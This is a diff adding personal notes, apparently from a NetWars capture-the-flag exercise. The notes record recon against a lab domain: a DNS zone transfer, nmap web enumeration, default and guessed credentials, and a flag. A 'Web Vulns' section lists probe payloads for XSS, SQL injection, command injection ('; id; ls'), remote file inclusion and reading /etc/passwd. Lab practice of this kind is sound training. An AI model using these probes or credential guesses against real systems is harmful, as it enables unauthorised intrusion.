@@ -1,0 +1,69 @@
+Usernames
+prosa@issplaylist.com
+
+Passwords:
+Speed0fsound
+Carolina1
+Jasmine1
+spacestation
+spacestation
+spacestation
+spacestation
+
+http://cam.issplaylist.com - admin/admin
+
+
+IPs:
+issplaylist.com - 10.142.146.10
+
+ns1.sunsetisp.com - 10.142.147.5
+
+
+DNS:
+dig +short @10.142.147.5 AXFR issplaylist.com
+issplaylist.com. root.issplaylist.com. 2022112801 3600 900 604800 86400
+ns1.sunsetisp.com.
+10.142.146.10
+10 mail.issplaylist.com.
+"NetWars{ReconRewards}"
+10.142.145.130
+10.142.145.170
+10.142.145.150
+10.142.147.40
+10.142.145.110
+10.142.146.30
+10.142.146.20
+10.142.145.160
+10.142.146.70
+10.142.145.120
+10.142.146.50
+10.142.146.10
+issplaylist.com. root.issplaylist.com. 2022112801 3600 900 604800 86400
+
+Camera
+dig +short @10.142.147.5 A cam.issplaylist.com
+10.142.145.170
+
+Web Vulns:
+
+
+    Cross-Site Scripting: Josh<script>alert(1);</script>
+    SQL Injection: Josh'
+    Command Injection: Josh; id; ls
+    Remote File Include: http://www.clippedbin.com
+    Local File IncludeI: /etc/passwd
+
+'':!--"<XSS>=&{()}
+
+<script>alert(1);</script>
+
+Webpage enumeration:
+nmap --script=http-enum www.issplaylist.com
+
+| http-enum: 
+|   /admin.html: Possible admin folder
+|_  /README.txt: Interesting, a readme.
+
+http://www.issplaylist.com/admin.html
+
+
